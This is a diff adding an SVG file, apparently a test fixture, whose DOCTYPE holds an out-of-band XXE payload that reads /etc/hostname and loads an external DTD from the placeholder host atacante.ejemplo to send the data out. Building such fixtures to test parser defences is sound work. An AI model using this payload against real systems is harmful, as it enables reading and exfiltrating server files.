@@ -1,0 +1,10 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!-- XXE fuera de banda: una entidad de parámetro que carga un DTD de otro sitio para sacar los datos -->
+<!DOCTYPE svg [
+    <!ENTITY % fichero SYSTEM "file:///etc/hostname">
+    <!ENTITY % dtd SYSTEM "https://atacante.ejemplo/sacar.dtd">
+    %dtd;
+]>
+<svg xmlns="http://www.w3.org/2000/svg" width="40" height="20" viewBox="0 0 40 20">
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
+</svg>
